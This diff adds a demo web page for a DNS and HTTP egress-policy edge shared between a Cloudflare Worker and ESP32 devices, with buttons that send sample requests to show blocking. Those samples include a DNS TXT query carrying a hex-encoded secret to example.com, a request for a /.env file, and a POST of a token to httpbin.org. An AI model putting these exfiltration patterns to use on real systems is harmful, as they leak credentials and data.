@@ -1,0 +1,122 @@
+<!doctype html>
+<html lang="en">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>pop · one policy, cloud edge + $15 edge</title>
+<style>
+  @import url("https://fonts.googleapis.com/css2?family=Google+Sans+Code:wght@400;600&family=Google+Sans+Flex:wght@400;600&display=swap");
+  :root { --bg: #fff; --soft: #f4f4f2; --ink: #18181b; --mut: #71717a; --line: #e4e4e7; --acc: #F38020; --ok: #15803d; --bad: #b91c1c; }
+  * { box-sizing: border-box; }
+  body { margin: 0; background: var(--bg); color: var(--ink); font: 15px/1.6 "Google Sans Flex", system-ui, sans-serif; }
+  main { max-width: 44rem; margin: 0 auto; padding: 2.5rem 1.25rem 4rem; }
+  h1 { font-size: 1.6rem; line-height: 1.2; margin: 0 0 .5rem; }
+  h2 { font-size: 1rem; margin: 2.2rem 0 .6rem; }
+  p { margin: .4rem 0; }
+  code, .mono { font-family: "Google Sans Code", ui-monospace, Menlo, monospace; font-size: 13px; }
+  code { background: var(--soft); padding: 1px 5px; border-radius: 4px; }
+  .mut { color: var(--mut); }
+  .tag { display: inline-block; font: 600 12px "Google Sans Code", monospace; color: #fff; background: var(--acc); border-radius: 99px; padding: 1px 9px; }
+  .edges { display: grid; grid-template-columns: repeat(3, 1fr); gap: .6rem; margin-top: 1rem; }
+  .edge { background: var(--soft); border-radius: 10px; padding: .7rem .8rem; }
+  .edge b { display: block; font-size: 13px; }
+  .edge .big { font: 600 20px "Google Sans Code", monospace; }
+  .dot { display: inline-block; width: 8px; height: 8px; border-radius: 50%; background: var(--line); margin-right: 6px; vertical-align: 1px; }
+  .dot.on { background: var(--ok); }
+  .try { display: grid; gap: .5rem; }
+  .row { display: flex; gap: .5rem; align-items: center; flex-wrap: wrap; }
+  button { font: 600 13px "Google Sans Flex", system-ui; border: 1px solid var(--line); background: #fff; color: var(--ink); border-radius: 8px; padding: .45rem .7rem; cursor: pointer; }
+  button:hover { border-color: var(--acc); }
+  .out { font: 13px "Google Sans Code", monospace; background: var(--soft); border-radius: 8px; padding: .6rem .75rem; min-height: 2.4rem; white-space: pre-wrap; }
+  table { width: 100%; border-collapse: collapse; font: 12.5px "Google Sans Code", monospace; }
+  td { padding: .25rem .35rem; border-bottom: 1px solid var(--line); vertical-align: top; }
+  td.b { color: var(--bad); } td.a { color: var(--ok); }
+  .edge-cloud { color: var(--acc); }
+</style>
+<main>
+  <span class="tag">bitproof pop</span>
+  <h1>One policy. A Cloudflare edge and a $15 edge. One state.</h1>
+  <p>This Worker runs the same PoP as two ESP32 sticks on a desk: a 454,305-domain blocklist, two proven 1.4 KB sequence kernels, and a rate limit. Each client costs <b>1 byte</b> of kernel state plus 1 rate byte. The sticks sync with each other over radio, and with this Worker through a bridge.</p>
+  <p class="mut">An attack that starts on one edge is blocked on the other. A ban on one edge is a ban on all of them.</p>
+
+  <div class="edges" id="edges"></div>
+
+  <h2>Try it</h2>
+  <div class="try">
+    <p class="mut" id="who"></p>
+    <div class="row">
+      <button data-q="vault.corp.internal" data-t="1">1. A vault.corp.internal</button>
+      <button data-q="7265647465616d2d7365637265742d746f6b656e.x7.example.com" data-t="16">2. TXT hex.x7.example.com</button>
+      <button data-q="ads.doubleclick.net" data-t="1">A ads.doubleclick.net</button>
+    </div>
+    <div class="row">
+      <button data-f="GET" data-u="https://httpbin.org/anything/.env">3. agent GET /.env</button>
+      <button data-f="POST" data-u="https://httpbin.org/post">4. agent POST httpbin.org</button>
+      <button id="reset">reset me</button>
+    </div>
+    <div class="out" id="out">DoH: <code>https://pop.customer0.dev/dns-query</code> · egress: <code>/fetch?url=</code></div>
+  </div>
+
+  <h2>Live decisions</h2>
+  <table id="log"></table>
+
+  <h2>How it works</h2>
+  <p>Kernel tables are generated from the same <code>policies/*.json</code> the sticks flash, and checked against them by exhaustive transition search (8 adapters, 68M transitions, 0 mismatches). Classification is a tested port of the firmware C.</p>
+  <p>The bridge pushes the sticks' state changes and bans to <code>/sync</code> and pulls the cloud's. The sticks pass it on to each other over ESP-NOW.</p>
+  <p class="mut">Limits: one Durable Object holds all state, in one region. Sync is a 200 ms poll, not a push. <code>/sync</code> and <code>/reset</code> have no auth: this is a demo. Classifiers are heuristics. Source: <a href="https://github.com/acoyfellow/bitproof/tree/main/pop">github.com/acoyfellow/bitproof/pop</a>.</p>
+</main>
+<script>
+  const me = Number(localStorage.popMe ?? (localStorage.popMe = 100 + Math.floor(Math.random() * 20000)));
+  const ecsIp = [10, (me >> 16) & 255, (me >> 8) & 255, me & 255];
+  const agent = "agent" + me;
+  const dnsId = ((10 * 16777216 + me) % 50000) % 25000, agentId = (me % 50000) % 25000;
+  document.getElementById("who").textContent = `you are DNS client 10.${ecsIp[1]}.${ecsIp[2]}.${ecsIp[3]} and ${agent}. Do 1 then 2, or 3 then 4.`;
+  const out = document.getElementById("out");
+
+  function dnsPacket(name, qtype) {
+    const b = [0x42, 0x42, 1, 0, 0, 1, 0, 0, 0, 0, 0, 1];
+    for (const l of name.split(".")) { b.push(l.length, ...[...l].map((c) => c.charCodeAt(0))); }
+    b.push(0, qtype >> 8, qtype & 255, 0, 1);
+    b.push(0, 0, 41, 16, 0, 0, 0, 0, 0, 0, 12, 0, 8, 0, 8, 0, 1, 32, 0, ...ecsIp);
+    return new Uint8Array(b);
+  }
+  const b64u = (u8) => btoa(String.fromCharCode(...u8)).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, "");
+  function answer(r) {
+    const rc = r[3] & 15, an = (r[6] << 8) | r[7];
+    if (rc === 3) return "NXDOMAIN"; if (rc === 5) return "REFUSED"; if (!an) return "NOERROR, no answer";
+    for (let i = r.length - 4; i > 12; i--) if (r[i - 10] === 0 && r[i - 9] === 1 && r[i - 8] === 0 && r[i - 7] === 1 && r[i - 2] === 0 && r[i - 1] === 4) return r.slice(i, i + 4).join(".");
+    return an + " answers";
+  }
+  document.querySelectorAll("[data-q]").forEach((b) => b.onclick = async () => {
+    const t0 = performance.now();
+    const r = await fetch("/dns-query?dns=" + b64u(dnsPacket(b.dataset.q, +b.dataset.t)));
+    const why = r.headers.get("x-bitproof");
+    out.textContent = `${b.dataset.t === "16" ? "TXT" : "A"} ${b.dataset.q.slice(0, 48)}\n-> ${answer(new Uint8Array(await r.arrayBuffer()))}  ${why ? "BLOCK " + why : "allow"}  ${Math.round(performance.now() - t0)} ms`;
+  });
+  document.querySelectorAll("[data-f]").forEach((b) => b.onclick = async () => {
+    const t0 = performance.now();
+    const r = await fetch("/fetch?url=" + encodeURIComponent(b.dataset.u), { method: b.dataset.f, headers: { "x-agent": agent }, body: b.dataset.f === "POST" ? "token=redteam_demo" : undefined });
+    const why = r.headers.get("x-bitproof");
+    out.textContent = `${b.dataset.f} ${b.dataset.u}\n-> ${r.status}  ${why ? "BLOCK " + why : "allow"}  ${Math.round(performance.now() - t0)} ms`;
+  });
+  document.getElementById("reset").onclick = async () => {
+    await fetch("/reset", { method: "POST", body: JSON.stringify({ client: dnsId, kind: 0 }) });
+    await fetch("/reset", { method: "POST", body: JSON.stringify({ client: agentId, kind: 1 }) });
+    out.textContent = "state cleared on every edge";
+  };
+
+  const esc = (s) => String(s).replace(/[&<>]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;" })[c]);
+  async function tick() {
+    try {
+      const s = await (await fetch("/state")).json();
+      const air = s.edges.find((e) => e.edge === "air");
+      document.getElementById("edges").innerHTML = `
+        <div class="edge"><b><span class="dot on"></span>cloud</b><span class="big">${s.dns + s.http}</span><div class="mut mono">decisions · ${s.dnsBlocked + s.httpBlocked} blocked</div></div>
+        <div class="edge"><b><span class="dot ${air && air.ageMs < 3000 ? "on" : ""}"></span>2 ESP32 sticks</b><span class="big">${air ? air.pushed : 0}</span><div class="mut mono">changes pushed · ${air ? air.pulled : 0} pulled${air ? ` · ${Math.round(air.ageMs)} ms ago` : " · offline"}</div></div>
+        <div class="edge"><b>shared state</b><span class="big">${s.trackedClients}</span><div class="mut mono">clients · ${s.bans} bans · ${(s.stateBytes / 1000) | 0} KB</div></div>`;
+      document.getElementById("log").innerHTML = s.log.slice(0, 14).map((l) => `<tr><td class="${l.edge === "cloud" ? "edge-cloud" : ""}">${esc(l.edge)}</td><td>${l.kind} #${l.client}</td><td>${esc(l.name.slice(0, 44))}</td><td class="${l.rules.length ? "b" : "a"}">${l.rules.length ? esc(l.rules.join(",")) : "allow"}</td></tr>`).join("");
+    } catch {}
+    setTimeout(tick, 1500);
+  }
+  tick();
+</script>
+</html>
